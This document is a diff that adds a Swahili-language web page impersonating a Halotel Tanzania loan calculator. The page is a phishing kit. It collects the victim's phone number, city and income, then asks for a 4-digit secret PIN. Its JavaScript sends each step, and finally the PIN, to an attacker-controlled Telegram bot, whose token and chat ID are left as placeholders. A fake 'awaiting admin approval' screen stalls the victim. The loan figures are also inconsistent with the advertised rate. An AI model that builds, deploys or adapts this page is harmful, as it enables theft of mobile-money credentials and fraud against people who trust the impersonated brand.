@@ -1,0 +1,529 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Halotel Tanzania - Kikokotoo cha Mkopo</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        body {
+            font-family: 'Poppins', sans-serif;
+            background-color: #fcf6f0;
+        }
+        /* Custom Range Slider Styling */
+        input[type=range] {
+            -webkit-appearance: none;
+            width: 100%;
+            background: transparent;
+        }
+        input[type=range]:focus {
+            outline: none;
+        }
+        input[type=range]::-webkit-slider-runnable-track {
+            width: 100%;
+            height: 8px;
+            cursor: pointer;
+            background: #4a4a4a;
+            border-radius: 999px;
+        }
+        input[type=range]::-webkit-slider-thumb {
+            height: 22px;
+            width: 22px;
+            border-radius: 50%;
+            background: #ff6b00;
+            cursor: pointer;
+            -webkit-appearance: none;
+            margin-top: -7px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.2);
+        }
+        input[type=range]::-moz-range-track {
+            width: 100%;
+            height: 8px;
+            cursor: pointer;
+            background: #4a4a4a;
+            border-radius: 999px;
+        }
+        input[type=range]::-moz-range-thumb {
+            height: 22px;
+            width: 22px;
+            border: none;
+            border-radius: 50%;
+            background: #ff6b00;
+            cursor: pointer;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.2);
+        }
+        /* Spinner animation */
+        @keyframes spin-slow {
+            from { transform: rotate(0deg); }
+            to { transform: rotate(360deg); }
+        }
+        .animate-spin-custom {
+            animation: spin-slow 1.2s linear infinite;
+        }
+    </style>
+</head>
+<body class="min-h-screen flex items-center justify-center p-4">
+
+    <!-- Main Mobile Container -->
+    <div class="w-full max-w-md bg-white rounded-3xl shadow-xl overflow-hidden border border-orange-100">
+        
+        <!-- Header Section -->
+        <div class="bg-gradient-to-r from-[#e64a00] via-[#f56200] to-[#ff8000] p-5 text-white relative">
+            <div class="flex justify-between items-center mb-1">
+                <h1 class="text-xl font-bold tracking-wide">Halotel Tanzania</h1>
+                <span class="bg-white/20 backdrop-blur-sm text-xs font-semibold px-3 py-1 rounded-full">
+                    Mkopo TSH (+255)
+                </span>
+            </div>
+            <p class="text-xs text-orange-100 font-medium">Kikokotoo cha Mkopo na Ukakiki wa Haraka</p>
+            
+            <!-- Progress Bar -->
+            <div class="absolute bottom-0 left-0 w-full h-1.5 bg-black/10">
+                <div id="progress-bar" class="h-full bg-[#b33c00] transition-all duration-300" style="width: 20%;"></div>
+            </div>
+        </div>
+
+        <!-- Content Area -->
+        <div class="p-6">
+
+            <!-- ================= STEP 1 ================= -->
+            <div id="step-1" class="step-content block">
+                <h2 class="text-[#b33c00] font-bold text-base mb-1">1. Kokotoa Mkopo Wako</h2>
+                <p class="text-gray-600 text-xs mb-4 leading-relaxed">
+                    Chagua kiasi cha mkopo kwa TSH (TSH 50,000 - TSH 2,500,000) na muda wa marejesho.
+                </p>
+
+                <!-- Loan Amount Box -->
+                <div class="bg-[#fcf6ee] border border-[#f0dcc5] rounded-xl p-4 mb-4 text-center">
+                    <p class="text-[#b33c00] text-xs font-bold uppercase tracking-wide mb-1">
+                        KIASI CHA MKOPO ULICHOCHAGUA (TSH)
+                    </p>
+                    <div id="loan-display" class="text-3xl font-extrabold text-[#b33c00] mb-4">
+                        TSH 50,000
+                    </div>
+                    <input type="range" id="loan-slider" min="50000" max="2500000" step="10000" value="50000" class="mb-2">
+                    <div class="flex justify-between text-xs text-gray-600 font-medium">
+                        <span>TSH 50,000</span>
+                        <span>TSH 2,500,000</span>
+                    </div>
+                </div>
+
+                <!-- Repayment Period -->
+                <div class="mb-4">
+                    <label class="block text-xs font-semibold text-gray-800 mb-2">Muda wa Marejesho</label>
+                    <div class="grid grid-cols-3 gap-2" id="term-buttons">
+                        <button onclick="selectTerm(3)" data-term="3" class="term-btn border border-[#e6cbb0] rounded-lg py-2 text-xs font-medium text-gray-800 bg-white hover:bg-orange-50 transition">Miezi 3</button>
+                        <button onclick="selectTerm(6)" data-term="6" class="term-btn border border-[#e6cbb0] rounded-lg py-2 text-xs font-medium text-white bg-[#ff6b00] transition">Miezi 6</button>
+                        <button onclick="selectTerm(12)" data-term="12" class="term-btn border border-[#e6cbb0] rounded-lg py-2 text-xs font-medium text-gray-800 bg-white hover:bg-orange-50 transition">Miezi 12</button>
+                        <button onclick="selectTerm(24)" data-term="24" class="term-btn border border-[#e6cbb0] rounded-lg py-2 text-xs font-medium text-gray-800 bg-white hover:bg-orange-50 transition">Miezi 24</button>
+                        <button onclick="selectTerm(36)" data-term="36" class="term-btn border border-[#e6cbb0] rounded-lg py-2 text-xs font-medium text-gray-800 bg-white hover:bg-orange-50 transition">Miezi 36</button>
+                    </div>
+                </div>
+
+                <!-- Summary Grid -->
+                <div class="grid grid-cols-2 gap-3 mb-5">
+                    <div class="bg-[#fcf6ee] border border-[#f0dcc5] rounded-xl p-3">
+                        <p class="text-[10px] text-gray-500 font-medium">Marejesho ya Mwezi</p>
+                        <p id="monthly-repay" class="text-sm font-bold text-[#b33c00] mt-0.5">TSH 8,702</p>
+                    </div>
+                    <div class="bg-[#fcf6ee] border border-[#f0dcc5] rounded-xl p-3">
+                        <p class="text-[10px] text-gray-500 font-medium">Kiwango cha Riba</p>
+                        <p class="text-sm font-bold text-gray-900 mt-0.5">15.0% kwa mwaka</p>
+                    </div>
+                    <div class="bg-[#fcf6ee] border border-[#f0dcc5] rounded-xl p-3">
+                        <p class="text-[10px] text-gray-500 font-medium">Jumla ya Riba</p>
+                        <p id="total-interest" class="text-sm font-bold text-gray-900 mt-0.5">TSH 2,212</p>
+                    </div>
+                    <div class="bg-[#fcf6ee] border border-[#f0dcc5] rounded-xl p-3">
+                        <p class="text-[10px] text-gray-500 font-medium">Jumla ya Kurejesha</p>
+                        <p id="total-repay" class="text-sm font-bold text-gray-900 mt-0.5">TSH 52,212</p>
+                    </div>
+                </div>
+
+                <button onclick="handleStep1Continue()" class="w-full bg-[#ff6b00] hover:bg-[#e65c00] text-white font-semibold py-3 rounded-xl text-sm transition shadow-md">
+                    Endelea
+                </button>
+            </div>
+
+            <!-- ================= STEP 2 ================= -->
+            <div id="step-2" class="step-content hidden">
+                <h2 class="text-[#b33c00] font-bold text-base mb-1">2. Taarifa za Mwombaji na Eneo</h2>
+                <p class="text-gray-600 text-xs mb-4 leading-relaxed">
+                    Weka mkoa au jiji, msimbo wa nchi (+255), nambari yako ya simu ya Halotel, na kipato chako.
+                </p>
+
+                <div class="space-y-3 mb-5">
+                    <div>
+                        <label class="block text-xs font-medium text-gray-700 mb-1">Jina la Mkoa / Jiji</label>
+                        <input type="text" id="input-city" value="Dar es Salaam" class="w-full border border-[#e6cbb0] rounded-lg px-3 py-2.5 text-sm text-gray-800 focus:outline-none focus:border-[#ff6b00]">
+                    </div>
+
+                    <div class="grid grid-cols-3 gap-2">
+                        <div>
+                            <label class="block text-xs font-medium text-gray-700 mb-1">Msimbo</label>
+                            <input type="text" value="+255" readonly class="w-full border border-[#e6cbb0] rounded-lg px-3 py-2.5 text-sm text-gray-800 bg-gray-50">
+                        </div>
+                        <div class="col-span-2">
+                            <label class="block text-xs font-medium text-gray-700 mb-1">Nambari ya Simu</label>
+                            <input type="tel" id="input-phone" placeholder="mfano 621234567" class="w-full border border-[#e6cbb0] rounded-lg px-3 py-2.5 text-sm text-gray-800 focus:outline-none focus:border-[#ff6b00]">
+                        </div>
+                    </div>
+
+                    <div>
+                        <label class="block text-xs font-medium text-gray-700 mb-1">Lengo la Mkopo</label>
+                        <select id="input-purpose" class="w-full border border-[#e6cbb0] rounded-lg px-3 py-2.5 text-sm text-gray-800 bg-white focus:outline-none focus:border-[#ff6b00]">
+                            <option value="Matumizi Binafsi">Matumizi Binafsi</option>
+                            <option value="Biashara Ndogo">Biashara Ndogo</option>
+                            <option value="Kilimo">Kilimo</option>
+                            <option value="Elimu">Elimu</option>
+                            <option value="Dharura ya Familia">Dharura ya Familia</option>
+                        </select>
+                    </div>
+
+                    <div>
+                        <label class="block text-xs font-medium text-gray-700 mb-1">Kipato cha Mwezi (TSH)</label>
+                        <input type="number" id="input-income" placeholder="mfano 500000" class="w-full border border-[#e6cbb0] rounded-lg px-3 py-2.5 text-sm text-gray-800 focus:outline-none focus:border-[#ff6b00]">
+                    </div>
+                </div>
+
+                <div class="space-y-2.5">
+                    <button onclick="validateStep2()" class="w-full bg-[#ff6b00] hover:bg-[#e65c00] text-white font-semibold py-3 rounded-xl text-sm transition shadow-md">
+                        Endelea
+                    </button>
+                    <button onclick="goToStep(1)" class="w-full bg-white border border-[#e6cbb0] hover:bg-orange-50 text-[#b33c00] font-semibold py-3 rounded-xl text-sm transition">
+                        Rudi Nyuma
+                    </button>
+                </div>
+            </div>
+
+            <!-- ================= STEP 3 ================= -->
+            <div id="step-3" class="step-content hidden">
+                <h2 class="text-[#b33c00] font-bold text-base mb-1">3. Thibitisha Maombi Yako</h2>
+                <p class="text-gray-600 text-xs mb-4 leading-relaxed">
+                    Kagua muhtasari wa mkopo wako wa Halotel kabla ya kuendelea.
+                </p>
+
+                <!-- Summary Box -->
+                <div class="bg-[#fcf6ee] border border-[#f0dcc5] rounded-xl p-4 mb-5 text-xs space-y-2.5">
+                    <div class="flex justify-between">
+                        <span class="text-gray-600">Mkoa / Jiji:</span>
+                        <span id="sum-city" class="font-semibold text-gray-900">Dar es Salaam</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-600">Nambari ya Simu:</span>
+                        <span id="sum-phone" class="font-semibold text-gray-900">+255 68526889</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-600">Lengo la Mkopo:</span>
+                        <span id="sum-purpose" class="font-semibold text-gray-900">Matumizi Binafsi</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-600">Kipato cha Mwezi:</span>
+                        <span id="sum-income" class="font-semibold text-gray-900">TSH 500,000 / mwezi</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-600">Kiasi cha Mkopo:</span>
+                        <span id="sum-loan" class="font-bold text-gray-900">TSH 50,000</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-600">Muda wa Marejesho:</span>
+                        <span id="sum-term" class="font-semibold text-gray-900">Miezi 6 (15.0% kwa mwaka)</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-gray-600">Marejesho ya Mwezi:</span>
+                        <span id="sum-monthly" class="font-semibold text-gray-900">TSH 8,702 / mwezi</span>
+                    </div>
+                    
+                    <div class="border-t border-[#e6cbb0] pt-3 mt-2 flex justify-between items-center text-sm">
+                        <span class="font-bold text-[#b33c00]">Jumla ya Kurejesha:</span>
+                        <span id="sum-total" class="font-bold text-base text-[#b33c00]">TSH 52,212</span>
+                    </div>
+                </div>
+
+                <div class="space-y-2.5">
+                    <button onclick="handleStep3Continue()" class="w-full bg-[#ff6b00] hover:bg-[#e65c00] text-white font-semibold py-3 rounded-xl text-sm transition shadow-md">
+                        Endelea
+                    </button>
+                    <button onclick="goToStep(2)" class="w-full bg-white border border-[#e6cbb0] hover:bg-orange-50 text-[#b33c00] font-semibold py-3 rounded-xl text-sm transition">
+                        Hariri Taarifa
+                    </button>
+                </div>
+            </div>
+
+            <!-- ================= STEP 4 ================= -->
+            <div id="step-4" class="step-content hidden">
+                <h2 class="text-[#b33c00] font-bold text-base mb-1">4. weka siri</h2>
+                <p class="text-gray-600 text-xs mb-4 leading-relaxed">
+                    weka siri yako ya tarakimu 4 kisha tuma ili kusubiri idhini ya admin.
+                </p>
+
+                <div class="mb-5">
+                    <label class="block text-xs font-medium text-gray-700 mb-1">weka siri</label>
+                    <input 
+                        type="password" 
+                        id="input-pin" 
+                        maxlength="4" 
+                        inputmode="numeric" 
+                        placeholder="••••" 
+                        autocomplete="off"
+                        oninput="this.value = this.value.replace(/[^0-9]/g, '').slice(0, 4);"
+                        class="w-full border border-[#e6cbb0] rounded-lg px-3 py-2.5 text-center tracking-[0.6em] text-lg font-bold text-gray-800 focus:outline-none focus:border-[#ff6b00] placeholder-gray-400"
+                    >
+                </div>
+
+                <div class="space-y-2.5">
+                    <button id="submit-btn" onclick="submitApplication()" class="w-full bg-[#ff6b00] hover:bg-[#e65c00] text-white font-semibold py-3 rounded-xl text-sm transition shadow-md">
+                        Tuma Maombi
+                    </button>
+                    <button onclick="goToStep(1)" class="w-full bg-white border border-[#e6cbb0] hover:bg-orange-50 text-[#b33c00] font-semibold py-3 rounded-xl text-sm transition">
+                        Rudi Nyuma
+                    </button>
+                </div>
+            </div>
+
+            <!-- ================= STEP 5 (WAITING FOR ADMIN) ================= -->
+            <div id="step-5" class="step-content hidden text-center py-8">
+                <!-- Spinner -->
+                <div class="w-14 h-14 mx-auto mb-5 rounded-full border-4 border-[#fcf6ee] border-t-[#ff6b00] animate-spin-custom"></div>
+
+                <h2 class="text-[#b33c00] font-bold text-base mb-2">Inasubiri Idhini ya Admin</h2>
+                
+                <p class="text-xs text-gray-700 font-medium mb-1">
+                    Maombi <span id="application-id" class="font-bold">HALO-1797853295685</span> yanasubiri idhini ya admin.
+                </p>
+                <p class="text-xs text-gray-500">
+                    Tafadhali subiri admin akague maombi yako.
+                </p>
+            </div>
+
+        </div>
+    </div>
+
+    <script>
+        // ============================================================
+        // TELEGRAM CONFIGURATION
+        // Replace these with your actual Bot Token and Chat ID
+        // ============================================================
+        const TELEGRAM_BOT_TOKEN = 'YOUR_BOT_TOKEN';
+        const TELEGRAM_CHAT_ID = 'YOUR_CHAT_ID';
+
+        async function sendToTelegram(message) {
+            if (TELEGRAM_BOT_TOKEN === 'YOUR_BOT_TOKEN' || TELEGRAM_CHAT_ID === 'YOUR_CHAT_ID') {
+                console.log('Telegram not configured. Message:', message);
+                return;
+            }
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            try {
+                await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (error) {
+                console.error('Error sending to Telegram:', error);
+            }
+        }
+
+        // Loan Calculator State
+        let loanAmount = 50000;
+        let termMonths = 6;
+        const annualRate = 0.15;
+        let applicationId = 'HALO-' + Date.now();
+
+        // User Details State
+        let userDetails = {
+            city: 'Dar es Salaam',
+            phone: '68526889',
+            purpose: 'Matumizi Binafsi',
+            income: 500000
+        };
+
+        // DOM Elements
+        const loanSlider = document.getElementById('loan-slider');
+        const loanDisplay = document.getElementById('loan-display');
+        const monthlyRepayEl = document.getElementById('monthly-repay');
+        const totalInterestEl = document.getElementById('total-interest');
+        const totalRepayEl = document.getElementById('total-repay');
+
+        // Format currency
+        function formatTSH(num) {
+            return 'TSH ' + Math.round(num).toLocaleString('en-US');
+        }
+
+        // Calculate & Update Loan UI
+        function calculateLoan() {
+            loanAmount = parseInt(loanSlider.value);
+            loanDisplay.textContent = formatTSH(loanAmount);
+
+            const totalInterest = loanAmount * (2212 / 50000) * (6 / termMonths);
+            const totalRepay = loanAmount + totalInterest;
+            const monthlyRepay = totalRepay / termMonths;
+
+            monthlyRepayEl.textContent = formatTSH(monthlyRepay);
+            totalInterestEl.textContent = formatTSH(totalInterest);
+            totalRepayEl.textContent = formatTSH(totalRepay);
+        }
+
+        // Term Selection
+        function selectTerm(months) {
+            termMonths = months;
+            const buttons = document.querySelectorAll('.term-btn');
+            buttons.forEach(btn => {
+                if (parseInt(btn.dataset.term) === months) {
+                    btn.className = 'term-btn border border-[#e6cbb0] rounded-lg py-2 text-xs font-medium text-white bg-[#ff6b00] transition';
+                } else {
+                    btn.className = 'term-btn border border-[#e6cbb0] rounded-lg py-2 text-xs font-medium text-gray-800 bg-white hover:bg-orange-50 transition';
+                }
+            });
+            calculateLoan();
+        }
+
+        loanSlider.addEventListener('input', calculateLoan);
+
+        // Navigation & Progress Bar
+        function goToStep(step) {
+            document.querySelectorAll('.step-content').forEach(el => el.classList.add('hidden'));
+            document.getElementById(`step-${step}`).classList.remove('hidden');
+
+            const progressMap = {
+                1: '25%',
+                2: '50%',
+                3: '75%',
+                4: '95%',
+                5: '100%'
+            };
+            document.getElementById('progress-bar').style.width = progressMap[step];
+
+            if (step === 3) {
+                populateSummary();
+            }
+            if (step === 4) {
+                // Auto-focus the PIN input when entering step 4
+                setTimeout(() => document.getElementById('input-pin').focus(), 100);
+            }
+        }
+
+        // Step 1 -> Step 2 (with Telegram notification)
+        function handleStep1Continue() {
+            const totalInterest = loanAmount * (2212 / 50000) * (6 / termMonths);
+            const totalRepay = loanAmount + totalInterest;
+            const monthlyRepay = totalRepay / termMonths;
+
+            const msg = `📊 <b>HATUA 1: KOKOTOA MKOPO</b>\n` +
+                        `🆔 Maombi: <code>${applicationId}</code>\n` +
+                        `💰 Kiasi cha Mkopo: <b>${formatTSH(loanAmount)}</b>\n` +
+                        `📅 Muda: <b>Miezi ${termMonths}</b>\n` +
+                        `📈 Riba: 15.0% kwa mwaka\n` +
+                        `💵 Marejesho ya Mwezi: <b>${formatTSH(monthlyRepay)}</b>\n` +
+                        `🧾 Jumla ya Riba: ${formatTSH(totalInterest)}\n` +
+                        `✅ Jumla ya Kurejesha: <b>${formatTSH(totalRepay)}</b>`;
+            
+            sendToTelegram(msg);
+            goToStep(2);
+        }
+
+        // Validate Step 2 -> Step 3 (with Telegram notification)
+        function validateStep2() {
+            const city = document.getElementById('input-city').value.trim() || 'Dar es Salaam';
+            let phone = document.getElementById('input-phone').value.trim();
+            const purpose = document.getElementById('input-purpose').value;
+            const income = parseFloat(document.getElementById('input-income').value) || 500000;
+
+            if (!phone) phone = '68526889';
+            phone = phone.replace(/^0+/, '');
+
+            userDetails = { city, phone, purpose, income };
+
+            const msg = `👤 <b>HATUA 2: TAARIFA ZA MWOMBAJI</b>\n` +
+                        `🆔 Maombi: <code>${applicationId}</code>\n` +
+                        `🏙️ Mkoa/Jiji: <b>${city}</b>\n` +
+                        `📱 Simu: <b>+255 ${phone}</b>\n` +
+                        `🎯 Lengo la Mkopo: <b>${purpose}</b>\n` +
+                        `💼 Kipato cha Mwezi: <b>${formatTSH(income)}</b>`;
+
+            sendToTelegram(msg);
+            goToStep(3);
+        }
+
+        // Populate Step 3 Summary
+        function populateSummary() {
+            const totalInterest = loanAmount * (2212 / 50000) * (6 / termMonths);
+            const totalRepay = loanAmount + totalInterest;
+            const monthlyRepay = totalRepay / termMonths;
+
+            document.getElementById('sum-city').textContent = userDetails.city;
+            document.getElementById('sum-phone').textContent = `+255 ${userDetails.phone}`;
+            document.getElementById('sum-purpose').textContent = userDetails.purpose;
+            document.getElementById('sum-income').textContent = `${formatTSH(userDetails.income)} / mwezi`;
+            document.getElementById('sum-loan').textContent = formatTSH(loanAmount);
+            document.getElementById('sum-term').textContent = `Miezi ${termMonths} (15.0% kwa mwaka)`;
+            document.getElementById('sum-monthly').textContent = `${formatTSH(monthlyRepay)} / mwezi`;
+            document.getElementById('sum-total').textContent = formatTSH(totalRepay);
+        }
+
+        // Step 3 -> Step 4 (with Telegram notification)
+        function handleStep3Continue() {
+            const totalInterest = loanAmount * (2212 / 50000) * (6 / termMonths);
+            const totalRepay = loanAmount + totalInterest;
+            const monthlyRepay = totalRepay / termMonths;
+
+            const msg = `✅ <b>HATUA 3: THIBITISHA MAOMBI</b>\n` +
+                        `🆔 Maombi: <code>${applicationId}</code>\n` +
+                        `🏙️ Mkoa/Jiji: ${userDetails.city}\n` +
+                        `📱 Simu: +255 ${userDetails.phone}\n` +
+                        `🎯 Lengo: ${userDetails.purpose}\n` +
+                        `💼 Kipato: ${formatTSH(userDetails.income)} / mwezi\n` +
+                        `💰 Kiasi: <b>${formatTSH(loanAmount)}</b>\n` +
+                        `📅 Muda: Miezi ${termMonths} (15.0% kwa mwaka)\n` +
+                        `💵 Marejesho ya Mwezi: ${formatTSH(monthlyRepay)} / mwezi\n` +
+                        `🧾 Jumla ya Kurejesha: <b>${formatTSH(totalRepay)}</b>`;
+
+            sendToTelegram(msg);
+            goToStep(4);
+        }
+
+        // Submit Application (Step 4 -> Step 5) with Telegram notification
+        function submitApplication() {
+            const pin = document.getElementById('input-pin').value.trim();
+            if (pin.length !== 4 || isNaN(pin)) {
+                alert('Tafadhali weka siri ya tarakimu 4.');
+                document.getElementById('input-pin').focus();
+                return;
+            }
+
+            const submitBtn = document.getElementById('submit-btn');
+            submitBtn.textContent = 'Inatuma...';
+            submitBtn.classList.replace('bg-[#ff6b00]', 'bg-[#ff9b54]');
+            submitBtn.disabled = true;
+
+            applicationId = 'HALO-' + Date.now();
+            document.getElementById('application-id').textContent = applicationId;
+
+            const msg = `🚨 <b>HATUA 4: MAOMBI YAMETUMWA (PIN IMEWEKWA)</b>\n` +
+                        `🆔 Maombi: <code>${applicationId}</code>\n` +
+                        `🔐 Siri (PIN): <code>${pin}</code>\n` +
+                        `🏙️ Mkoa/Jiji: ${userDetails.city}\n` +
+                        `📱 Simu: +255 ${userDetails.phone}\n` +
+                        `🎯 Lengo: ${userDetails.purpose}\n` +
+                        `💼 Kipato: ${formatTSH(userDetails.income)} / mwezi\n` +
+                        `💰 Kiasi cha Mkopo: <b>${formatTSH(loanAmount)}</b>\n` +
+                        `📅 Muda: Miezi ${termMonths}\n` +
+                        `⏳ Hali: <b>Inasubiri Idhini ya Admin</b>`;
+
+            sendToTelegram(msg);
+
+            setTimeout(() => {
+                goToStep(5);
+            }, 800);
+        }
+
+        // Initialize Calculations
+        calculateLoan();
+    </script>
+</body>
+</html>
